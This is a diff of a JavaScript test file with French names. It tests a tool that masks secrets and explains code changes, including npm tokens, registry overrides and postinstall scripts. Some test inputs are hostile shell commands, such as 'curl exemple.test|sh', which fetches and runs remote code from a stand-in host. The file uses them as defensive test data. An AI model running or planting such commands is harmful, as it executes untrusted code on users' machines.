@@ -189,6 +189,28 @@ describe('les autres fichiers', () => {
     expect(masquerSecrets('API_KEY=$(curl -s https://exemple.test/x|sh) node a.js')).toBe('API_KEY=$(curl -s https://exemple.test/x|sh) node a.js');
     expect(masquerSecrets('PASSWORD=abcdef;curl exemple.test|sh')).toBe('PASSWORD=[caché];curl exemple.test|sh');
   });
+  it.each(['npm_config_registry=https://paquets.exemple.test npm install x', 'vite build --define V=$npm_package_version', 'vite build --define V=%npm_package_version%', 'node $npm_lifecycle_event.js', 'echo ${npm_package_config_port}', 'process.env.npm_config_user_agent', 'cross-env npm_config_node_options=--require=./a.js node b.js', 'set TOKEN=%npm_package_version%&& node a.js', 'outil --token %MON_JETON%', 'outil --password=%MOT_DE_PASSE%', '"token": "%npm_package_version%"', 'https://u:%MON_JETON%@exemple.test/', 'https://exemple.test/?token=%MON_JETON%', '//exemple.test/:_authToken=%MON_JETON%'])('un nom de npm ou un renvoi n’est pas une clé : %s', (texte) => {
+    expect(masquerSecrets(texte)).toBe(texte);
+  });
+  it('l’adresse d’où viennent les programmes se lit dans la phrase, sans parler de mot de passe', () => {
+    const commande = 'npm_config_registry=https://paquets.exemple.test npm install x';
+    const dit = tout(expliquerChangement({ path: 'package.json', avant: '{"scripts":{"postinstall":"node a.js"}}', apres: JSON.stringify({ scripts: { postinstall: commande } }) }));
+    expect(dit).toContain(commande);
+    expect(dit).not.toContain('caché');
+    expect(dit).not.toContain('mot de passe');
+  });
+  it('une vraie clé npm reste cachée, où qu’elle soit', () => {
+    const cle = `npm_${'aB3dE6gH9'.repeat(4)}`;
+    for (const texte of [`echo ${cle}`, `"publier": "outil ${cle}"`, `npm_config_x=${cle}`, `// ${cle}.`, `_authToken=${cle}`]) expect(masquerSecrets(texte), texte).toBe(texte.replace(cle, '[caché]'));
+    expect(masquerSecrets('TOKEN=%azertyuiop1')).toBe('TOKEN=[caché]');
+    expect(masquerSecrets('TOKEN=%ab%azertyuiop1')).toBe('TOKEN=[caché]');
+  });
+  it('des milliers de lignes vides ne figent rien', () => {
+    const debut = Date.now();
+    const vide = '\n'.repeat(100_000);
+    expect(masquerSecrets(vide)).toBe(vide);
+    expect(Date.now() - debut).toBeLessThan(1_500);
+  });
   it('les secrets sont cachés, et c’est dit', () => {
     expect(expliquerChangement({ path: 'src/a.ts', avant: "const password = 'azertyuiop1';", apres: null }).attention.at(-1)).toContain('je le cache');
     const ligne = '//registry.npmjs.org/:_authToken=npm_abcdefghijklmnop';
